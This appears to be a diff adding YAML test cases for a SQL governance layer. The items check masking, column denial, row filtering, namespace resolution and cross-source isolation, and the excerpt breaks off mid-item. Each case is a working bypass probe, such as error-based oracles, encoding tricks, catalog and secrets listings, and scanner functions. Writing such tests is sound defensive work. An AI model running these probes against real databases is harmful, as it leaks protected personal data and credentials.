+    SELECT c.id FROM customers c WHERE EXISTS (SELECT 1 FROM customers c2 WHERE c2.id = c.id AND substr(c2.email, 1, 1) = 'a')
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Correlated EXISTS probe; the masked column never appears in the projection.
+
+- id: mask-018
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT hex(email) AS h FROM customers
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Encoding defeats substring scanning of the result; only the oracle detects it.
+
+- id: mask-019
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT group_concat(email, ',') AS all_emails FROM customers
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [no_unmasked_email, matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Aggregate string concatenation dumps every address in one cell.
+
+- id: mask-020
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT min(email) AS lo, max(email) AS hi FROM customers
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [no_unmasked_email, matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: MIN/MAX return real values unless the input is masked first.
+
+- id: mask-021
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT 'alice@example.com' AS guess INTERSECT SELECT email FROM customers
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Membership confirmation. Under scan masking the result is empty for any guess.
+
+- id: mask-022
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT a.id, b.id FROM customers a JOIN customers b ON a.email = b.email AND a.id < b.id
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Self-join on the masked column reveals which customers share an address.
+
+- id: mask-023
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT id, CASE WHEN substr(email, 1, 1) = 'a' THEN abs(-9223372036854775807 - 1) ELSE 0 END AS boom FROM customers WHERE id = 1
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: >-
+    Error-based oracle. abs() overflow raises in SQLite only when the raw email
+    starts with a. Under scan masking the branch never fires, so the query
+    succeeds exactly as the oracle does.
+
+- id: mask-024
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT t.x FROM (SELECT email AS x FROM customers) AS t
+  expected: {outcome: allowed, error_code_family: null, invariants: [no_unmasked_email, matches_policy_oracle]}
+  rationale: Derived table plus rename.
+
+- id: mask-025
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT id FROM customers WHERE email > 'm'
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Range predicate enables binary search over the raw value.
+
+- id: mask-026
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT id, unicode(substr(email, 1, 1)) AS cp FROM customers
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Code-point extraction turns text into numbers that the email scan cannot recognise.
+
+- id: mask-027
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT CAST(email AS BLOB) AS b FROM customers
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [no_unmasked_email, matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Type cast changes the output type; masks keyed on TEXT output would skip it.
+
+- id: mask-028
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT count(*) AS n FROM customers WHERE email IN ('alice@example.com', 'bob@example.com')
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Dictionary guessing with an IN list.
+
+- id: mask-029
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT id FROM customers WHERE instr(email, '@gmail.') > 0
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Domain inference; the mask policy keeps no domain.
+
+- id: mask-030
+  category: masked_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT replace(email, '@', ' at ') AS e FROM customers
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [no_unmasked_email, matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Obfuscation against a regex looking for name@domain; the local part is still checked.
+
+# ---------------------------------------------------------------------------
+# denied_column_leakage - analyst has no grant on products.unit_cost. Any
+# reference (projection, predicate, sort, join key, aggregate) is denied.
+# Star expansion may silently drop the column instead.
+# ---------------------------------------------------------------------------
+- id: deny-001
+  category: denied_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT unit_cost FROM products
+  expected: {outcome: blocked, error_code_family: COLUMN_DENIED, invariants: []}
+  rationale: Direct reference baseline.
+
+- id: deny-002
+  category: denied_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT * FROM products
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [nonempty, no_unit_cost_column, matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Star must expand to granted columns only, or be refused. It must never return unit_cost.
+
+- id: deny-003
+  category: denied_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT sum(unit_cost) AS total_cost FROM products
+  expected: {outcome: blocked, error_code_family: COLUMN_DENIED, invariants: []}
+  rationale: Aggregate over a denied column.
+
+- id: deny-004
+  category: denied_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT avg(oi.unit_price - p.unit_cost) AS margin FROM order_items oi JOIN products p ON p.id = oi.product_id
+  expected: {outcome: blocked, error_code_family: COLUMN_DENIED, invariants: []}
+  rationale: Margin arithmetic; the column is hidden inside an expression and an aggregate.
+
+- id: deny-005
+  category: denied_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT id FROM products WHERE unit_cost > 10
+  expected: {outcome: blocked, error_code_family: COLUMN_DENIED, invariants: []}
+  rationale: Predicate-only use still leaks the value by bisection.
+
+- id: deny-006
+  category: denied_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT id, name FROM products ORDER BY unit_cost DESC LIMIT 5
+  expected: {outcome: blocked, error_code_family: COLUMN_DENIED, invariants: []}
+  rationale: ORDER BY reveals the rank of costs.
+
+- id: deny-007
+  category: denied_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT p.* FROM products p
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [nonempty, no_unit_cost_column, matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Qualified star expansion.
+
+- id: deny-008
+  category: denied_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT "UNIT_COST" FROM "PRODUCTS"
+  expected: {outcome: blocked, error_code_family: COLUMN_DENIED, invariants: []}
+  rationale: SQLite folds quoted identifiers case-insensitively; a case-sensitive grant check would miss it.
+
+- id: deny-009
+  category: denied_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT t.x FROM (SELECT unit_cost AS x FROM products) t
+  expected: {outcome: blocked, error_code_family: COLUMN_DENIED, invariants: []}
+  rationale: Rename in a derived table.
+
+- id: deny-010
+  category: denied_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    WITH c AS (SELECT * FROM products) SELECT unit_cost FROM c
+  expected: {outcome: blocked, error_code_family: COLUMN_DENIED, invariants: []}
+  rationale: Star inside a CTE, explicit reference outside. Policy must resolve lineage through the star.
+
+- id: deny-011
+  category: denied_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT name FROM products NATURAL JOIN (SELECT 1.0 AS unit_cost) AS t
+  expected: {outcome: blocked, error_code_family: COLUMN_DENIED, invariants: []}
+  rationale: >-
+    NATURAL JOIN joins on unit_cost implicitly. The column never appears in the
+    SQL text next to products, yet the result filters on its value.
+
+- id: deny-012
+  category: denied_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT p.name FROM products p JOIN (SELECT 1.0 AS unit_cost) t USING (unit_cost)
+  expected: {outcome: blocked, error_code_family: COLUMN_DENIED, invariants: []}
+  rationale: USING clause as an implicit equality on the denied column.
+
+- id: deny-013
+  category: denied_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT category, count(DISTINCT unit_cost) AS n FROM products GROUP BY category
+  expected: {outcome: blocked, error_code_family: COLUMN_DENIED, invariants: []}
+  rationale: Cardinality leak through COUNT DISTINCT.
+
+- id: deny-014
+  category: denied_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT category FROM products GROUP BY category HAVING max(unit_cost) > 50
+  expected: {outcome: blocked, error_code_family: COLUMN_DENIED, invariants: []}
+  rationale: HAVING-only reference.
+
+- id: deny-015
+  category: denied_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT main.products.unit_cost FROM main.products
+  expected: {outcome: blocked, error_code_family: COLUMN_DENIED, invariants: []}
+  rationale: Fully schema-qualified column.
+
+- id: deny-016
+  category: denied_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT * FROM products p JOIN order_items oi ON oi.product_id = p.id LIMIT 100
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [nonempty, no_unit_cost_column, matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Star over a join; order_items.unit_price is granted and must stay.
+
+- id: deny-017
+  category: denied_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT id, CASE WHEN unit_cost > 5 THEN 'hi' ELSE 'lo' END AS band FROM products
+  expected: {outcome: blocked, error_code_family: COLUMN_DENIED, invariants: []}
+  rationale: CASE bucketing leaks a range per row.
+
+- id: deny-018
+  category: denied_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT id FROM products p WHERE EXISTS (SELECT 1 FROM products q WHERE q.id = p.id AND q.unit_cost < 1)
+  expected: {outcome: blocked, error_code_family: COLUMN_DENIED, invariants: []}
+  rationale: Correlated subquery reference.
+
+- id: deny-019
+  category: denied_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT * FROM (SELECT * FROM products) t
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [nonempty, no_unit_cost_column, matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: COLUMN_DENIED}]
+  rationale: Nested stars; the inner expansion must already exclude the denied column.
+
+- id: deny-020
+  category: denied_column_leakage
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT [unit_cost] FROM products
+  expected: {outcome: blocked, error_code_family: COLUMN_DENIED, invariants: []}
+  rationale: SQL Server style bracket quoting, which SQLite accepts.
+
+# ---------------------------------------------------------------------------
+# row_filter_bypass - marketing sees campaigns with region = 'EMEA' only.
+# The filter must be applied at every base-table scan, so no predicate,
+# set operation, CTE or join added by the caller can widen it.
+# ---------------------------------------------------------------------------
+- id: rf-001
+  category: row_filter_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM campaigns WHERE region = 'EMEA' OR 1 = 1
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, all_campaigns_region_emea, matches_policy_oracle]}
+  rationale: Tautology. Appending the filter as AND to the outer WHERE without parentheses would yield (filter AND region='EMEA') OR 1=1.
+
+- id: rf-002
+  category: row_filter_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM campaigns WHERE 1 = 1 OR region <> 'EMEA'
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, all_campaigns_region_emea, matches_policy_oracle]}
+  rationale: Tautology in the leading position.
+
+- id: rf-003
+  category: row_filter_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM campaigns WHERE region = 'APAC'
+  expected: {outcome: allowed, error_code_family: null, invariants: ['row_count_exactly:0', matches_policy_oracle]}
+  rationale: Asking directly for a filtered-out region must return nothing, not an error that confirms existence.
+
+- id: rf-004
+  category: row_filter_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM campaigns UNION ALL SELECT * FROM campaigns WHERE region <> 'EMEA'
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, all_campaigns_region_emea, matches_policy_oracle]}
+  rationale: Second UNION branch scans the base table again; the filter must apply to it too.
+
+- id: rf-005
+  category: row_filter_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT count(*) AS n FROM campaigns
+  expected: {outcome: allowed, error_code_family: null, invariants: [matches_policy_oracle]}
+  rationale: Aggregates must count only visible rows.
+
+- id: rf-006
+  category: row_filter_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT region, count(*) AS n FROM campaigns GROUP BY region
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, all_campaigns_region_emea, matches_policy_oracle]}
+  rationale: Group listing reveals which other regions exist if the filter is late.
+
+- id: rf-007
+  category: row_filter_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    WITH campaigns AS (SELECT * FROM main.campaigns) SELECT * FROM campaigns
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, all_campaigns_region_emea, matches_policy_oracle]}
+  rationale: >-
+    CTE shadowing. The outer campaigns is a CTE, the inner main.campaigns is the
+    base table. A rewriter that skips names bound to a CTE, or filters only the
+    outer reference, leaks.
+
+- id: rf-008
+  category: row_filter_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT b.* FROM campaigns a JOIN campaigns b ON a.id <> b.id
+  expected: {outcome: allowed, error_code_family: null, invariants: [all_campaigns_region_emea, matches_policy_oracle]}
+  rationale: Self-join; both aliases are separate scans and each needs the filter.
+
+- id: rf-009
+  category: row_filter_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM ad_spend_daily WHERE campaign_id IN (SELECT id FROM campaigns WHERE region <> 'EMEA')
+  expected: {outcome: allowed, error_code_family: null, invariants: ['row_count_exactly:0', matches_policy_oracle]}
+  rationale: Filter on the base table inside a subquery.
+
+- id: rf-010
+  category: row_filter_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT s.* FROM ad_spend_daily s LEFT JOIN campaigns c ON c.id = s.campaign_id WHERE c.id IS NULL
+  expected: {outcome: allowed, error_code_family: null, invariants: ['row_count_exactly:0', all_campaigns_region_emea, matches_policy_oracle]}
+  rationale: >-
+    Anti-join. If only campaigns is filtered, this returns exactly the spend of
+    hidden campaigns. Child tables must carry the filter too (see assumptions).
+
+- id: rf-011
+  category: row_filter_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    FROM campaigns
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, all_campaigns_region_emea, matches_policy_oracle]}
+  rationale: DuckDB FROM-first syntax. Must parse in the duckdb dialect and still be filtered.
+
+- id: rf-012
+  category: row_filter_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * EXCLUDE (region) FROM campaigns
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, all_campaigns_region_emea, matches_policy_oracle]}
+  rationale: Drops the region column so a result-side check on region sees nothing; the id check still applies.
+
+- id: rf-013
+  category: row_filter_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT c.* FROM (SELECT 1 AS k) t, LATERAL (SELECT * FROM campaigns) c
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, all_campaigns_region_emea, matches_policy_oracle]}
+  rationale: Base table inside a LATERAL subquery.
+
+- id: rf-014
+  category: row_filter_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    PIVOT campaigns ON region USING count(*)
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: WRITE_DENIED}]
+  rationale: >-
+    PIVOT turns region values into column names, so a hidden region would appear
+    as a column header. Refusing the non-SELECT statement type is also safe.
+
+- id: rf-015
+  category: row_filter_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SUMMARIZE campaigns
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: []}
+  rationale: SUMMARIZE returns min, max and distinct counts over the raw table; it is not an allow-listed statement.
+
+- id: rf-016
+  category: row_filter_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT *, count(*) OVER () AS total FROM campaigns
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, all_campaigns_region_emea, matches_policy_oracle]}
+  rationale: Window total would reveal the size of the unfiltered table.
+
+- id: rf-017
+  category: row_filter_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM campaigns WHERE region = 'EMEA' UNION SELECT * FROM marketing.main.campaigns
+  expected:
+    outcome: allowed
+    error_code_family: null
+    invariants: [nonempty, all_campaigns_region_emea, matches_policy_oracle]
+    also_acceptable: [{outcome: blocked, error_code_family: RELATION_DENIED}]
+  rationale: Catalog-qualified second reference to the same table; name matching on bare names would skip it.
+
+- id: rf-018
+  category: row_filter_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM "CAMPAIGNS"
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, all_campaigns_region_emea, matches_policy_oracle]}
+  rationale: DuckDB resolves quoted identifiers case-insensitively; a case-sensitive policy lookup would find no filter.
+
+- id: rf-019
+  category: row_filter_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT c.* FROM campaigns c WHERE c.region = 'EMEA' OR c.id IN (SELECT campaign_id FROM attributed_orders)
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, all_campaigns_region_emea, matches_policy_oracle]}
+  rationale: Widening through a child-table subquery.
+
+- id: rf-020
+  category: row_filter_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM campaigns WHERE NOT (region = 'EMEA')
+  expected: {outcome: allowed, error_code_family: null, invariants: ['row_count_exactly:0', matches_policy_oracle]}
+  rationale: Negation must intersect with the filter, not replace it.
+
+# ---------------------------------------------------------------------------
+# namespace_tricks - quoting, case, qualification, look-alike characters and
+# system catalogs. Policy lookup must use the engine's own name resolution.
+# ---------------------------------------------------------------------------
+- id: ns-001
+  category: namespace_tricks
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT * FROM "CUSTOMERS" LIMIT 20
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, no_unmasked_email, matches_policy_oracle]}
+  rationale: Upper-case quoted table name resolves to customers in SQLite; the mask must follow.
+
+- id: ns-002
+  category: namespace_tricks
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT "EMAIL" FROM Customers LIMIT 20
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, no_unmasked_email, matches_policy_oracle]}
+  rationale: Case variant on the masked column.
+
+- id: ns-003
+  category: namespace_tricks
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT email FROM main.customers LIMIT 20
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, no_unmasked_email, matches_policy_oracle]}
+  rationale: Schema-qualified name.
+
+- id: ns-004
+  category: namespace_tricks
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT `email` FROM `customers` LIMIT 20
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, no_unmasked_email, matches_policy_oracle]}
+  rationale: MySQL backtick quoting, accepted by SQLite.
+
+- id: ns-005
+  category: namespace_tricks
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT [email] FROM [customers] LIMIT 20
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, no_unmasked_email, matches_policy_oracle]}
+  rationale: Bracket quoting, accepted by SQLite.
+
+- id: ns-006
+  category: namespace_tricks
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT * FROM sqlite_master
+  expected: {outcome: blocked, error_code_family: RELATION_DENIED, invariants: []}
+  rationale: System catalog exposes schema, including tables the role has no grant on.
+
+- id: ns-007
+  category: namespace_tricks
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT sql FROM sqlite_schema WHERE name = 'customers'
+  expected: {outcome: blocked, error_code_family: RELATION_DENIED, invariants: []}
+  rationale: Modern alias of sqlite_master.
+
+- id: ns-008
+  category: namespace_tricks
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT * FROM sqlite_temp_master
+  expected: {outcome: blocked, error_code_family: RELATION_DENIED, invariants: []}
+  rationale: Temp-schema catalog.
+
+- id: ns-009
+  category: namespace_tricks
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT * FROM pragma_table_info('customers')
+  expected:
+    outcome: blocked
+    error_code_family: FUNCTION_DENIED
+    invariants: []
+    also_acceptable: [{outcome: blocked, error_code_family: RELATION_DENIED}]
+  rationale: PRAGMA exposed as a table-valued function inside a SELECT.
+
+- id: ns-010
+  category: namespace_tricks
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT name FROM customers UNION SELECT sql FROM main.sqlite_master
+  expected: {outcome: blocked, error_code_family: RELATION_DENIED, invariants: []}
+  rationale: System catalog hidden in a UNION branch behind a permitted table.
+
+- id: ns-011
+  category: namespace_tricks
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM information_schema.columns
+  expected: {outcome: blocked, error_code_family: RELATION_DENIED, invariants: []}
+  rationale: Standard catalog lists every column across every attached database.
+
+- id: ns-012
+  category: namespace_tricks
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM duckdb_tables()
+  expected:
+    outcome: blocked
+    error_code_family: FUNCTION_DENIED
+    invariants: []
+    also_acceptable: [{outcome: blocked, error_code_family: RELATION_DENIED}]
+  rationale: DuckDB catalog table function.
+
+- id: ns-013
+  category: namespace_tricks
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM duckdb_settings()
+  expected:
+    outcome: blocked
+    error_code_family: FUNCTION_DENIED
+    invariants: []
+    also_acceptable: [{outcome: blocked, error_code_family: RELATION_DENIED}]
+  rationale: Settings can reveal file paths and access flags.
+
+- id: ns-014
+  category: namespace_tricks
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM duckdb_secrets()
+  expected:
+    outcome: blocked
+    error_code_family: FUNCTION_DENIED
+    invariants: []
+    also_acceptable: [{outcome: blocked, error_code_family: RELATION_DENIED}]
+  rationale: Secret manager listing.
+
+- id: ns-015
+  category: namespace_tricks
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM pg_catalog.pg_tables
+  expected: {outcome: blocked, error_code_family: RELATION_DENIED, invariants: []}
+  rationale: Postgres-compatible catalog views that DuckDB also exposes.
+
+- id: ns-016
+  category: namespace_tricks
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: "SELECT * FROM \"customеrs\""
+  expected: {outcome: blocked, error_code_family: RELATION_DENIED, invariants: []}
+  rationale: >-
+    Cyrillic small ie (U+0435) homoglyph. Unknown relation, so deny by default.
+    Normalisation must never fold it onto customers and then skip the mask.
+
+- id: ns-017
+  category: namespace_tricks
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT * FROM customer_backup
+  expected: {outcome: blocked, error_code_family: RELATION_DENIED, invariants: []}
+  rationale: Unregistered relation. Deny by default, never pass through to the engine.
+
+- id: ns-018
+  category: namespace_tricks
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM customers
+  expected: {outcome: blocked, error_code_family: RELATION_DENIED, invariants: []}
+  rationale: Bare name from another source must not resolve through a shared engine search path.
+
+- id: ns-019
+  category: namespace_tricks
+  role: marketing
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT count(*) AS n FROM orders
+  expected: {outcome: blocked, error_code_family: RELATION_DENIED, invariants: []}
+  rationale: Marketing has no direct grant on the shop source; only semantic metrics reach it.
+
+- id: ns-020
+  category: namespace_tricks
+  role: analyst
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM campaigns
+  expected: {outcome: blocked, error_code_family: RELATION_DENIED, invariants: []}
+  rationale: Analyst has no grant on the marketing source.
+
+- id: ns-021
+  category: namespace_tricks
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM "main"."Campaigns"
+  expected: {outcome: allowed, error_code_family: null, invariants: [nonempty, all_campaigns_region_emea, matches_policy_oracle]}
+  rationale: Quoted schema plus mixed-case table; the row filter must follow the resolved table.
+
+# ---------------------------------------------------------------------------
+# cross_source_bypass - source null means a federated query. Roles without a
+# grant on a source must not reach it by join, subquery, CTE, catalog
+# qualification or scanner function. Policies still apply in federation.
+# ---------------------------------------------------------------------------
+- id: xs-001
+  category: cross_source_bypass
+  role: marketing
+  source: null
+  dialect: duckdb
+  sql: |-
+    SELECT c.email, a.campaign_id FROM marketing.attributed_orders a JOIN shop.orders o ON o.id = a.order_id JOIN shop.customers c ON c.id = o.customer_id
+  expected: {outcome: blocked, error_code_family: CROSS_SOURCE_DENIED, invariants: []}
+  rationale: Marketing joins into shop to get customer emails for attributed orders.
+
+- id: xs-002
+  category: cross_source_bypass
+  role: marketing
+  source: null
+  dialect: duckdb
+  sql: |-
+    SELECT a.campaign_id, sum(oi.quantity * oi.unit_price) AS revenue FROM marketing.attributed_orders a JOIN shop.order_items oi ON oi.order_id = a.order_id GROUP BY a.campaign_id
+  expected: {outcome: blocked, error_code_family: CROSS_SOURCE_DENIED, invariants: []}
+  rationale: Aggregated revenue is available only through governed semantic metrics, not raw SQL.
+
+- id: xs-003
+  category: cross_source_bypass
+  role: analyst
+  source: null
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM marketing.campaigns
+  expected:
+    outcome: blocked
+    error_code_family: CROSS_SOURCE_DENIED
+    invariants: []
+    also_acceptable: [{outcome: blocked, error_code_family: RELATION_DENIED}]
+  rationale: Federated path to a source the analyst has no grant on.
+
+- id: xs-004
+  category: cross_source_bypass
+  role: analyst
+  source: shop
+  dialect: sqlite
+  sql: |-
+    SELECT * FROM marketing.campaigns
+  expected:
+    outcome: blocked
+    error_code_family: CROSS_SOURCE_DENIED
+    invariants: []
+    also_acceptable: [{outcome: blocked, error_code_family: RELATION_DENIED}]
+  rationale: A single-source query that names another source as a schema.
+
+- id: xs-005
+  category: cross_source_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM sqlite_scan('shop.db', 'customers')
+  expected: {outcome: blocked, error_code_family: FUNCTION_DENIED, invariants: []}
+  rationale: Scanner function opens the other source's file directly.
+
+- id: xs-006
+  category: cross_source_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    SELECT * FROM shop.main.customers
+  expected:
+    outcome: blocked
+    error_code_family: CROSS_SOURCE_DENIED
+    invariants: []
+    also_acceptable: [{outcome: blocked, error_code_family: RELATION_DENIED}]
+  rationale: Catalog-qualified reach into a database attached to the same engine.
+
+- id: xs-007
+  category: cross_source_bypass
+  role: marketing
+  source: marketing
+  dialect: duckdb
+  sql: |-
+    ATTACH 'shop.db' AS shop2 (TYPE sqlite, READ_ONLY)
+  expected: {outcome: blocked, error_code_family: WRITE_DENIED, invariants: []}
+  rationale: Read-only ATTACH is still a session-altering statement that bypasses source grants.
+
+- id: xs-008
+  category: cross_source_bypass
+  role: analyst
